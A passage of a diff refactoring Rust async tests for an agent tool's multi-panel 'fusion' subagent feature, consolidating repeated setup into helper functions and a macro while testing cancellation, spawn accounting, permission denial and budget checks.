         let tool = AgentTool::new(bctx).with_test_fusion(fusion.clone());
         let prompt = prompt_display(
             tool.prompt(&tool_api::tool_trait::PromptOptions {
@@ -2598,15 +2492,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
         );
         assert!(!prompt.contains("fusion-panel"));
         let result = tool
-            .call(
-                serde_json::json!({
-                    "description": "deliberate",
-                    "prompt": "review this",
-                    "subagent_type": "fusion"
-                }),
-                fresh_fusion_ctx_with_registry(Arc::new(ToolRegistry::new())),
-                fresh_tx(),
-            )
+            .call(fusion_review_input(), fresh_fusion_ctx(), fresh_tx())
             .await
             .expect("an unanalyzed run is Ok");
         let material = model_content_text(&result);
@@ -2650,23 +2536,14 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
         bus.attach_sink(sink.clone()).await;
         let spawner = arc_mock_spawner();
         let bctx = wired_ctx_with_bus(spawner, bus).await;
-        let fusion = Arc::new(ScriptedFusion {
-            enabled: true,
-            result: sample_fusion_result(lingxi_core::host::FusionStatus::Analyzed),
-            runs: std::sync::atomic::AtomicUsize::new(0),
-        });
+        let fusion = scripted_fusion(
+            true,
+            sample_fusion_result(lingxi_core::host::FusionStatus::Analyzed),
+        );
         let tool = AgentTool::new(bctx).with_test_fusion(fusion.clone());
-        tool.call(
-            serde_json::json!({
-                "description": "deliberate",
-                "prompt": "review this",
-                "subagent_type": "fusion"
-            }),
-            fresh_fusion_ctx_with_registry(Arc::new(ToolRegistry::new())),
-            fresh_tx(),
-        )
-        .await
-        .expect("Completed is Ok");
+        tool.call(fusion_review_input(), fresh_fusion_ctx(), fresh_tx())
+            .await
+            .expect("Completed is Ok");
 
         let events = sink.events().await;
         let started: Vec<_> = events.iter().filter(|e| e.name == AGENT_STARTED).collect();
@@ -2718,7 +2595,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
             settlement_failure: Some("durable receipt rejected".into()),
         }));
         let output = tool.call(serde_json::json!({"description":"deliberate","prompt":"review this","subagent_type":"fusion"}),
-            fresh_fusion_ctx_with_registry(Arc::new(ToolRegistry::new())), fresh_tx()).await.expect("computed answer remains available");
+            fresh_fusion_ctx(), fresh_tx()).await.expect("computed answer remains available");
         assert!(output.is_error);
         assert_eq!(projection_value(&output.data)["status"], "failed");
         assert_eq!(
@@ -2768,12 +2645,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
         use lingxi_core::host::task_registry::TaskRegistryHandle;
         let spawner = arc_mock_spawner();
         let registry = arc_mock_task_registry();
-        let bctx = wired_ctx(
-            spawner,
-            registry.clone(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let bctx = ctx_with_tasks(spawner, registry.clone());
         let mut result = sample_fusion_result(lingxi_core::host::FusionStatus::Analyzed);
         // Panel 3 never reached the subagent spawner (e.g. `PoolFull`) —
         // the orchestrator still returns `Ok` because `partial_ok` is
@@ -2786,23 +2658,11 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
             error_detail: Some("pool full".into()),
             usage: None,
         };
-        let fusion = Arc::new(ScriptedFusion {
-            enabled: true,
-            result,
-            runs: std::sync::atomic::AtomicUsize::new(0),
-        });
+        let fusion = scripted_fusion(true, result);
         let tool = AgentTool::new(bctx).with_test_fusion(fusion.clone());
-        tool.call(
-            serde_json::json!({
-                "description": "deliberate",
-                "prompt": "review this",
-                "subagent_type": "fusion"
-            }),
-            fresh_fusion_ctx_with_registry(Arc::new(ToolRegistry::new())),
-            fresh_tx(),
-        )
-        .await
-        .expect("2 of 3 panels succeeding under partial_ok is Ok");
+        tool.call(fusion_review_input(), fresh_fusion_ctx(), fresh_tx())
+            .await
+            .expect("2 of 3 panels succeeding under partial_ok is Ok");
         assert_eq!(
             registry.get_total_agent_spawns(),
             2,
@@ -2828,12 +2688,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
         use lingxi_core::host::task_registry::TaskRegistryHandle;
         let spawner = arc_mock_spawner();
         let registry = arc_mock_task_registry();
-        let bctx = wired_ctx(
-            spawner,
-            registry.clone(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let bctx = ctx_with_tasks(spawner, registry.clone());
         let mut result = sample_fusion_result(lingxi_core::host::FusionStatus::Analyzed);
         // Panel 3's task was killed before it ever called the spawner, so
         // no subagent was allocated and no provider call was made.
@@ -2845,23 +2700,11 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
             error_detail: None,
             usage: None,
         };
-        let fusion = Arc::new(ScriptedFusion {
-            enabled: true,
-            result,
-            runs: std::sync::atomic::AtomicUsize::new(0),
-        });
+        let fusion = scripted_fusion(true, result);
         let tool = AgentTool::new(bctx).with_test_fusion(fusion.clone());
-        tool.call(
-            serde_json::json!({
-                "description": "deliberate",
-                "prompt": "review this",
-                "subagent_type": "fusion"
-            }),
-            fresh_fusion_ctx_with_registry(Arc::new(ToolRegistry::new())),
-            fresh_tx(),
-        )
-        .await
-        .expect("2 of 3 panels succeeding under partial_ok is Ok");
+        tool.call(fusion_review_input(), fresh_fusion_ctx(), fresh_tx())
+            .await
+            .expect("2 of 3 panels succeeding under partial_ok is Ok");
         assert_eq!(
             registry.get_total_agent_spawns(),
             2,
@@ -2874,12 +2717,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     async fn fusion_ok_result_prefers_sealed_allocated_facts_over_panel_categories() {
         use lingxi_core::host::task_registry::TaskRegistryHandle;
         let registry = arc_mock_task_registry();
-        let bctx = wired_ctx(
-            arc_mock_spawner(),
-            registry.clone(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let bctx = ctx_with_tasks(arc_mock_spawner(), registry.clone());
         let mut result = sample_fusion_result(lingxi_core::host::FusionStatus::Analyzed);
         // The third panel timed out/panicked before its allocation receipt was
         // observed. Its category is not proof of non-dispatch, so the legacy
@@ -2897,17 +2735,9 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
             allocated_panels: 2,
             settlement_failure: None,
         }));
-        tool.call(
-            serde_json::json!({
-                "description": "deliberate",
-                "prompt": "review this",
-                "subagent_type": "fusion"
-            }),
-            fresh_fusion_ctx_with_registry(Arc::new(ToolRegistry::new())),
-            fresh_tx(),
-        )
-        .await
-        .expect("prepared result succeeds");
+        tool.call(fusion_review_input(), fresh_fusion_ctx(), fresh_tx())
+            .await
+            .expect("prepared result succeeds");
         assert_eq!(
             registry.get_total_agent_spawns(),
             2,
@@ -3006,29 +2836,15 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
             }
         }
         let spawner = arc_mock_spawner();
-        let mut bctx = wired_ctx(
-            spawner,
-            arc_mock_task_registry(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let mut bctx = ctx_with_spawner(spawner);
         bctx.permission_gate = Some(Arc::new(DenyFusionGate));
-        let fusion = Arc::new(ScriptedFusion {
-            enabled: true,
-            result: sample_fusion_result(lingxi_core::host::FusionStatus::Analyzed),
-            runs: std::sync::atomic::AtomicUsize::new(0),
-        });
+        let fusion = scripted_fusion(
+            true,
+            sample_fusion_result(lingxi_core::host::FusionStatus::Analyzed),
+        );
         let tool = AgentTool::new(bctx).with_test_fusion(fusion.clone());
         let err = tool
-            .call(
-                serde_json::json!({
-                    "description": "deliberate",
-                    "prompt": "review this",
-                    "subagent_type": "fusion"
-                }),
-                fresh_fusion_ctx_with_registry(Arc::new(ToolRegistry::new())),
-                fresh_tx(),
-            )
+            .call(fusion_review_input(), fresh_fusion_ctx(), fresh_tx())
             .await
             .unwrap_err();
         match err {
@@ -3053,27 +2869,14 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     #[tokio::test]
     async fn fusion_preflight_error_surfaces_invalid_configuration_before_the_not_found_gate() {
         let spawner = arc_mock_spawner();
-        let bctx = wired_ctx(
-            spawner,
-            arc_mock_task_registry(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let bctx = ctx_with_spawner(spawner);
         let tool = AgentTool::new(bctx).with_test_fusion(Arc::new(PreflightRejectedFusion {
             error: lingxi_core::host::FusionError::InvalidConfiguration(
                 "fusion.maxPanel must be between 1 and 12".into(),
             ),
         }));
         let err = tool
-            .call(
-                serde_json::json!({
-                    "description": "deliberate",
-                    "prompt": "review this",
-                    "subagent_type": "fusion"
-                }),
-                fresh_fusion_ctx_with_registry(Arc::new(ToolRegistry::new())),
-                fresh_tx(),
-            )
+            .call(fusion_review_input(), fresh_fusion_ctx(), fresh_tx())
             .await
             .unwrap_err();
         match err {
@@ -3110,25 +2913,12 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
         use lingxi_core::host::task_registry::TaskRegistryHandle;
         let spawner = arc_mock_spawner();
         let registry = arc_mock_task_registry();
-        let bctx = wired_ctx(
-            spawner,
-            registry.clone(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let bctx = ctx_with_tasks(spawner, registry.clone());
         let tool = AgentTool::new(bctx).with_test_fusion(Arc::new(ErroringFusion {
             error: lingxi_core::host::FusionError::MinPanelsNotMet,
         }));
         let err = tool
-            .call(
-                serde_json::json!({
-                    "description": "deliberate",
-                    "prompt": "review this",
-                    "subagent_type": "fusion"
-                }),
-                fresh_fusion_ctx_with_registry(Arc::new(ToolRegistry::new())),
-                fresh_tx(),
-            )
+            .call(fusion_review_input(), fresh_fusion_ctx(), fresh_tx())
             .await
             .unwrap_err();
         assert!(
@@ -3149,25 +2939,12 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     #[tokio::test]
     async fn fusion_cancelled_maps_to_aborted_not_invalid_input() {
         let spawner = arc_mock_spawner();
-        let bctx = wired_ctx(
-            spawner,
-            arc_mock_task_registry(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let bctx = ctx_with_spawner(spawner);
         let tool = AgentTool::new(bctx).with_test_fusion(Arc::new(ErroringFusion {
             error: lingxi_core::host::FusionError::Cancelled,
         }));
         let err = tool
-            .call(
-                serde_json::json!({
-                    "description": "deliberate",
-                    "prompt": "review this",
-                    "subagent_type": "fusion"
-                }),
-                fresh_fusion_ctx_with_registry(Arc::new(ToolRegistry::new())),
-                fresh_tx(),
-            )
+            .call(fusion_review_input(), fresh_fusion_ctx(), fresh_tx())
             .await
             .unwrap_err();
         assert!(
@@ -3226,25 +3003,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
             )
         }
 
-        fn agent_surface(&self) -> lingxi_core::host::FusionAgentSurface {
-            lingxi_core::host::FusionAgentSurface {
-                enabled: true,
-                quality_panel_count: 3,
-                fast_panel_count: 2,
-                max_panel: 8,
-                ..lingxi_core::host::FusionAgentSurface::default()
-            }
-        }
-
-        fn resolve_parent_profile(
-            &self,
-            _parent_model: &str,
-            explicit_profile: Option<&str>,
-        ) -> Option<String> {
-            explicit_profile
-                .map(str::to_string)
-                .or_else(|| Some("resolved-profile".into()))
-        }
+        standard_fusion_surface!();
     }
 
     /// [round-2 review, finding 13] `Cancelled` observed after ONLY the
@@ -3291,25 +3050,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
             )
         }
 
-        fn agent_surface(&self) -> lingxi_core::host::FusionAgentSurface {
-            lingxi_core::host::FusionAgentSurface {
-                enabled: true,
-                quality_panel_count: 3,
-                fast_panel_count: 2,
-                max_panel: 8,
-                ..lingxi_core::host::FusionAgentSurface::default()
-            }
-        }
-
-        fn resolve_parent_profile(
-            &self,
-            _parent_model: &str,
-            explicit_profile: Option<&str>,
-        ) -> Option<String> {
-            explicit_profile
-                .map(str::to_string)
-                .or_else(|| Some("resolved-profile".into()))
-        }
+        standard_fusion_surface!();
     }
 
     /// F008: `Cancelled` observed BEFORE any panel spawned (the
@@ -3324,25 +3065,12 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
         use lingxi_core::host::task_registry::TaskRegistryHandle;
         let spawner = arc_mock_spawner();
         let registry = arc_mock_task_registry();
-        let bctx = wired_ctx(
-            spawner,
-            registry.clone(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let bctx = ctx_with_tasks(spawner, registry.clone());
         let tool = AgentTool::new(bctx).with_test_fusion(Arc::new(ErroringFusion {
             error: lingxi_core::host::FusionError::Cancelled,
         }));
         let err = tool
-            .call(
-                serde_json::json!({
-                    "description": "deliberate",
-                    "prompt": "review this",
-                    "subagent_type": "fusion"
-                }),
-                fresh_fusion_ctx_with_registry(Arc::new(ToolRegistry::new())),
-                fresh_tx(),
-            )
+            .call(fusion_review_input(), fresh_fusion_ctx(), fresh_tx())
             .await
             .unwrap_err();
         assert!(matches!(err, ToolError::Aborted), "{err:?}");
@@ -3363,24 +3091,11 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
         use lingxi_core::host::task_registry::TaskRegistryHandle;
         let spawner = arc_mock_spawner();
         let registry = arc_mock_task_registry();
-        let bctx = wired_ctx(
-            spawner,
-            registry.clone(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let bctx = ctx_with_tasks(spawner, registry.clone());
         let tool =
             AgentTool::new(bctx).with_test_fusion(Arc::new(CancelledAfterPrespawnEventOnlyFusion));
         let err = tool
-            .call(
-                serde_json::json!({
-                    "description": "deliberate",
-                    "prompt": "review this",
-                    "subagent_type": "fusion"
-                }),
-                fresh_fusion_ctx_with_registry(Arc::new(ToolRegistry::new())),
-                fresh_tx(),
-            )
+            .call(fusion_review_input(), fresh_fusion_ctx(), fresh_tx())
             .await
             .unwrap_err();
         assert!(matches!(err, ToolError::Aborted), "{err:?}");
@@ -3400,23 +3115,10 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
         use lingxi_core::host::task_registry::TaskRegistryHandle;
         let spawner = arc_mock_spawner();
         let registry = arc_mock_task_registry();
-        let bctx = wired_ctx(
-            spawner,
-            registry.clone(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let bctx = ctx_with_tasks(spawner, registry.clone());
         let tool = AgentTool::new(bctx).with_test_fusion(Arc::new(CancelledAfterPanelSpawnFusion));
         let err = tool
-            .call(
-                serde_json::json!({
-                    "description": "deliberate",
-                    "prompt": "review this",
-                    "subagent_type": "fusion"
-                }),
-                fresh_fusion_ctx_with_registry(Arc::new(ToolRegistry::new())),
-                fresh_tx(),
-            )
+            .call(fusion_review_input(), fresh_fusion_ctx(), fresh_tx())
             .await
             .unwrap_err();
         assert!(matches!(err, ToolError::Aborted), "{err:?}");
@@ -3465,25 +3167,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
             )
         }
 
-        fn agent_surface(&self) -> lingxi_core::host::FusionAgentSurface {
-            lingxi_core::host::FusionAgentSurface {
-                enabled: true,
-                quality_panel_count: 3,
-                fast_panel_count: 2,
-                max_panel: 8,
-                ..lingxi_core::host::FusionAgentSurface::default()
-            }
-        }
-
-        fn resolve_parent_profile(
-            &self,
-            _parent_model: &str,
-            explicit_profile: Option<&str>,
-        ) -> Option<String> {
-            explicit_profile
-                .map(str::to_string)
-                .or_else(|| Some("resolved-profile".into()))
-        }
+        standard_fusion_surface!();
     }
 
     /// A prepared executor that reports an explicit zero-allocation terminal
@@ -3550,25 +3234,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
             ))
         }
 
-        fn agent_surface(&self) -> lingxi_core::host::FusionAgentSurface {
-            lingxi_core::host::FusionAgentSurface {
-                enabled: true,
-                quality_panel_count: 3,
-                fast_panel_count: 2,
-                max_panel: 8,
-                ..lingxi_core::host::FusionAgentSurface::default()
-            }
-        }
-
-        fn resolve_parent_profile(
-            &self,
-            _parent_model: &str,
-            explicit_profile: Option<&str>,
-        ) -> Option<String> {
-            explicit_profile
-                .map(str::to_string)
-                .or_else(|| Some("resolved-profile".into()))
-        }
+        standard_fusion_surface!();
     }
 
     /// [round-2 review, finding 4] A parent that owns the Fusion call future
@@ -3580,48 +3246,17 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
         use lingxi_core::host::task_registry::TaskRegistryHandle;
         let spawner = arc_mock_spawner();
         let registry = arc_mock_task_registry();
-        let bctx = wired_ctx(
-            spawner,
-            registry.clone(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let bctx = ctx_with_tasks(spawner, registry.clone());
         let (started_tx, started_rx) = oneshot::channel();
         let (settled_tx, settled_rx) = oneshot::channel();
         let tool = AgentTool::new(bctx).with_test_fusion(
             PreparedKnownZeroNeverCompletesFusion::new(started_tx, settled_tx),
         );
 
-        let cancel = tokio_util::sync::CancellationToken::new();
-        let mut ctx = fresh_fusion_ctx_with_registry(Arc::new(ToolRegistry::new()));
-        ctx.cancel = Some(cancel.clone());
-
-        let cancel_for_task = cancel.clone();
-        tokio::spawn(async move {
+        let completed = fusion_completes_before_cancel(&tool, async move {
             let _ = started_rx.await;
-            cancel_for_task.cancel();
-        });
-        // Keep the owned future inside the race's scope. Leaving this block
-        // drops the true future (not merely the `Pin<&mut _>` handle
-        // `tokio::pin!` shadows it with) when cancellation wins, which is the
-        // lifetime boundary this defensive test is meant to cover.
-        let completed = {
-            let call_future = tool.call(
-                serde_json::json!({
-                    "description": "deliberate",
-                    "prompt": "review this",
-                    "subagent_type": "fusion"
-                }),
-                ctx,
-                fresh_tx(),
-            );
-            tokio::pin!(call_future);
-            tokio::select! {
-                biased;
-                () = cancel.cancelled() => false,
-                _ = &mut call_future => true,
-            }
-        };
+        })
+        .await;
         assert!(!completed, "fusion call must not complete on its own");
 
         settled_rx
@@ -3645,39 +3280,13 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     async fn fusion_dropped_legacy_run_only_future_keeps_unknown_reservation_charged() {
         use lingxi_core::host::task_registry::TaskRegistryHandle;
         let registry = arc_mock_task_registry();
-        let bctx = wired_ctx(
-            arc_mock_spawner(),
-            registry.clone(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let bctx = ctx_with_tasks(arc_mock_spawner(), registry.clone());
         let (started_tx, started_rx) = oneshot::channel();
         let tool = AgentTool::new(bctx).with_test_fusion(NeverCompletesFusion::new(started_tx));
-        let cancel = tokio_util::sync::CancellationToken::new();
-        let mut ctx = fresh_fusion_ctx_with_registry(Arc::new(ToolRegistry::new()));
-        ctx.cancel = Some(cancel.clone());
-        let cancel_for_task = cancel.clone();
-        tokio::spawn(async move {
+        let completed = fusion_completes_before_cancel(&tool, async move {
             let _ = started_rx.await;
-            cancel_for_task.cancel();
-        });
-        let completed = {
-            let call_future = tool.call(
-                serde_json::json!({
-                    "description": "deliberate",
-                    "prompt": "review this",
-                    "subagent_type": "fusion"
-                }),
-                ctx,
-                fresh_tx(),
-            );
-            tokio::pin!(call_future);
-            tokio::select! {
-                biased;
-                () = cancel.cancelled() => false,
-                _ = &mut call_future => true,
-            }
-        };
+        })
+        .await;
         assert!(!completed);
         for _ in 0..200 {
             tokio::task::yield_now().await;
@@ -3737,67 +3346,23 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
             )
         }
 
-        fn agent_surface(&self) -> lingxi_core::host::FusionAgentSurface {
-            lingxi_core::host::FusionAgentSurface {
-                enabled: true,
-                quality_panel_count: 3,
-                fast_panel_count: 2,
-                max_panel: 8,
-                ..lingxi_core::host::FusionAgentSurface::default()
-            }
-        }
-
-        fn resolve_parent_profile(
-            &self,
-            _parent_model: &str,
-            explicit_profile: Option<&str>,
-        ) -> Option<String> {
-            explicit_profile
-                .map(str::to_string)
-                .or_else(|| Some("resolved-profile".into()))
-        }
+        standard_fusion_surface!();
     }
 
     #[tokio::test]
     async fn fusion_dropped_future_refunds_the_panels_that_never_resolved() {
         use lingxi_core::host::task_registry::TaskRegistryHandle;
         let registry = arc_mock_task_registry();
-        let bctx = wired_ctx(
-            arc_mock_spawner(),
-            registry.clone(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let bctx = ctx_with_tasks(arc_mock_spawner(), registry.clone());
         let tool =
             AgentTool::new(bctx).with_test_fusion(Arc::new(DispatchesFewerPanelsThenHangsFusion {
                 panels_allocated: None,
             }));
 
-        let cancel = tokio_util::sync::CancellationToken::new();
-        let mut ctx = fresh_fusion_ctx_with_registry(Arc::new(ToolRegistry::new()));
-        ctx.cancel = Some(cancel.clone());
-        let cancel_for_task = cancel.clone();
-        tokio::spawn(async move {
+        let completed = fusion_completes_before_cancel(&tool, async move {
             tokio::time::sleep(std::time::Duration::from_millis(20)).await;
-            cancel_for_task.cancel();
-        });
-        let completed = {
-            let call_future = tool.call(
-                serde_json::json!({
-                    "description": "deliberate",
-                    "prompt": "review this",
-                    "subagent_type": "fusion"
-                }),
-                ctx,
-                fresh_tx(),
-            );
-            tokio::pin!(call_future);
-            tokio::select! {
-                biased;
-                () = cancel.cancelled() => false,
-                _ = &mut call_future => true,
-            }
-        };
+        })
+        .await;
         assert!(!completed, "fusion call must not complete on its own");
 
         for _ in 0..2000 {
@@ -3827,42 +3392,16 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     async fn fusion_dropped_future_charges_only_the_panels_the_spawner_allocated() {
         use lingxi_core::host::task_registry::TaskRegistryHandle;
         let registry = arc_mock_task_registry();
-        let bctx = wired_ctx(
-            arc_mock_spawner(),
-            registry.clone(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let bctx = ctx_with_tasks(arc_mock_spawner(), registry.clone());
         let tool =
             AgentTool::new(bctx).with_test_fusion(Arc::new(DispatchesFewerPanelsThenHangsFusion {
                 panels_allocated: Some(1),
             }));
 
-        let cancel = tokio_util::sync::CancellationToken::new();
-        let mut ctx = fresh_fusion_ctx_with_registry(Arc::new(ToolRegistry::new()));
-        ctx.cancel = Some(cancel.clone());
-        let cancel_for_task = cancel.clone();
-        tokio::spawn(async move {
+        let completed = fusion_completes_before_cancel(&tool, async move {
             tokio::time::sleep(std::time::Duration::from_millis(20)).await;
-            cancel_for_task.cancel();
-        });
-        let completed = {
-            let call_future = tool.call(
-                serde_json::json!({
-                    "description": "deliberate",
-                    "prompt": "review this",
-                    "subagent_type": "fusion"
-                }),
-                ctx,
-                fresh_tx(),
-            );
-            tokio::pin!(call_future);
-            tokio::select! {
-                biased;
-                () = cancel.cancelled() => false,
-                _ = &mut call_future => true,
-            }
-        };
+        })
+        .await;
         assert!(!completed, "fusion call must not complete on its own");
 
         for _ in 0..2000 {
@@ -3897,11 +3436,10 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
         bus.attach_sink(sink.clone()).await;
         let spawner = arc_mock_spawner();
         let bctx = wired_ctx_with_bus(spawner, bus).await;
-        let fusion = Arc::new(ScriptedFusion {
-            enabled: true,
-            result: sample_fusion_result(lingxi_core::host::FusionStatus::Analyzed),
-            runs: std::sync::atomic::AtomicUsize::new(0),
-        });
+        let fusion = scripted_fusion(
+            true,
+            sample_fusion_result(lingxi_core::host::FusionStatus::Analyzed),
+        );
         let tool = AgentTool::new(bctx).with_test_fusion(fusion.clone());
         let err = tool
             .call(
@@ -3911,7 +3449,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
                     "subagent_type": "fusion",
                     "run_in_background": true
                 }),
-                fresh_fusion_ctx_with_registry(Arc::new(ToolRegistry::new())),
+                fresh_fusion_ctx(),
                 fresh_tx(),
             )
             .await
@@ -4000,25 +3538,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
             )
         }
 
-        fn agent_surface(&self) -> lingxi_core::host::FusionAgentSurface {
-            lingxi_core::host::FusionAgentSurface {
-                enabled: true,
-                quality_panel_count: 3,
-                fast_panel_count: 2,
-                max_panel: 8,
-                ..lingxi_core::host::FusionAgentSurface::default()
-            }
-        }
-
-        fn resolve_parent_profile(
-            &self,
-            _parent_model: &str,
-            explicit_profile: Option<&str>,
-        ) -> Option<String> {
-            explicit_profile
-                .map(str::to_string)
-                .or_else(|| Some("resolved-profile".into()))
-        }
+        standard_fusion_surface!();
     }
 
     async fn run_fusion_with_dispatched_total(
@@ -4035,12 +3555,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
     ) -> u64 {
         use lingxi_core::host::task_registry::TaskRegistryHandle;
         let registry = arc_mock_task_registry();
-        let bctx = wired_ctx(
-            arc_mock_spawner(),
-            registry.clone(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let bctx = ctx_with_tasks(arc_mock_spawner(), registry.clone());
         let tool =
             AgentTool::new(bctx).with_test_fusion(Arc::new(DispatchesFewerPanelsThenFailsFusion {
                 dispatched_total,
@@ -4048,15 +3563,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
                 error,
             }));
         let _ = tool
-            .call(
-                serde_json::json!({
-                    "description": "deliberate",
-                    "prompt": "review this",
-                    "subagent_type": "fusion"
-                }),
-                fresh_fusion_ctx_with_registry(Arc::new(ToolRegistry::new())),
-                fresh_tx(),
-            )
+            .call(fusion_review_input(), fresh_fusion_ctx(), fresh_tx())
             .await
             .expect_err("scripted terminal error");
         registry.get_total_agent_spawns()
@@ -4125,34 +3632,17 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
         use lingxi_core::host::task_registry::TaskRegistryHandle;
 
         let registry = arc_mock_task_registry();
-        let bctx = wired_ctx(
-            arc_mock_spawner(),
-            registry.clone(),
-            arc_mock_mailbox(),
-            arc_mock_budget(u64::MAX),
-        );
+        let bctx = ctx_with_tasks(arc_mock_spawner(), registry.clone());
         let mut result = sample_fusion_result(lingxi_core::host::FusionStatus::Analyzed);
         // The third of the three resolved panels was REJECTED by the spawner
         // before any child existed — the exact shape `panel.rs` finishes as
         // `error_category: "spawn"`.
         result.panels[2].status = lingxi_core::host::PanelRunStatus::Failed;
         result.panels[2].error_category = Some("spawn".into());
-        let tool = AgentTool::new(bctx).with_test_fusion(Arc::new(ScriptedFusion {
-            enabled: true,
-            result,
-            runs: std::sync::atomic::AtomicUsize::new(0),
-        }));
-        tool.call(
-            serde_json::json!({
-                "description": "deliberate",
-                "prompt": "review this",
-                "subagent_type": "fusion"
-            }),
-            fresh_fusion_ctx_with_registry(Arc::new(ToolRegistry::new())),
-            fresh_tx(),
-        )
-        .await
-        .expect("scripted Ok result");
+        let tool = AgentTool::new(bctx).with_test_fusion(scripted_fusion(true, result));
+        tool.call(fusion_review_input(), fresh_fusion_ctx(), fresh_tx())
+            .await
+            .expect("scripted Ok result");
         let ok_charged = registry.get_total_agent_spawns();
         assert_eq!(
             ok_charged, 2,
@@ -4373,11 +3863,10 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
         let bus = Arc::new(AnalyticsBus::new());
         bus.attach_sink(sink.clone()).await;
         let bctx = wired_ctx_with_bus(arc_mock_spawner(), bus).await;
-        let fusion = Arc::new(ScriptedFusion {
-            enabled: true,
-            result: sample_fusion_result(lingxi_core::host::FusionStatus::Analyzed),
-            runs: std::sync::atomic::AtomicUsize::new(0),
-        });
+        let fusion = scripted_fusion(
+            true,
+            sample_fusion_result(lingxi_core::host::FusionStatus::Analyzed),
+        );
         let tool = AgentTool::new(bctx).with_test_fusion(fusion.clone());
         let err = tool
             .call(
@@ -4387,7 +3876,7 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
                     "subagent_type": "fusion",
                     "cross_provider": true
                 }),
-                fresh_fusion_ctx_with_registry(Arc::new(ToolRegistry::new())),
+                fresh_fusion_ctx(),
                 fresh_tx(),
             )
             .await
@@ -4436,22 +3925,13 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
         bus.attach_sink(sink.clone()).await;
         let mut bctx = wired_ctx_with_bus(arc_mock_spawner(), bus).await;
         bctx.budget_enforcer = None;
-        let fusion = Arc::new(ScriptedFusion {
-            enabled: true,
-            result: sample_fusion_result(lingxi_core::host::FusionStatus::Analyzed),
-            runs: std::sync::atomic::AtomicUsize::new(0),
-        });
+        let fusion = scripted_fusion(
+            true,
+            sample_fusion_result(lingxi_core::host::FusionStatus::Analyzed),
+        );
         let tool = AgentTool::new(bctx).with_test_fusion(fusion.clone());
         let err = tool
-            .call(
-                serde_json::json!({
-                    "description": "deliberate",
-                    "prompt": "review this",
-                    "subagent_type": "fusion"
-                }),
-                fresh_fusion_ctx_with_registry(Arc::new(ToolRegistry::new())),
-                fresh_tx(),
-            )
+            .call(fusion_review_input(), fresh_fusion_ctx(), fresh_tx())
             .await
             .expect_err("an unwired budget enforcer must reject");
         assert!(
@@ -4505,27 +3985,16 @@ If more agents are genuinely needed, ask the user to raise LINGXI_MAX_SUBAGENTS_
             let bus = Arc::new(AnalyticsBus::new());
             bus.attach_sink(sink.clone()).await;
             let bctx = wired_ctx_with_bus(arc_mock_spawner(), bus).await;
-            let tool = AgentTool::new(bctx).with_test_fusion(Arc::new(ScriptedFusion {
-                enabled: true,
-                result: sample_fusion_result(lingxi_core::host::FusionStatus::Analyzed),
-                runs: std::sync::atomic::AtomicUsize::new(0),
-            }));
-            let mut input = serde_json::json!({
-                "description": "deliberate",
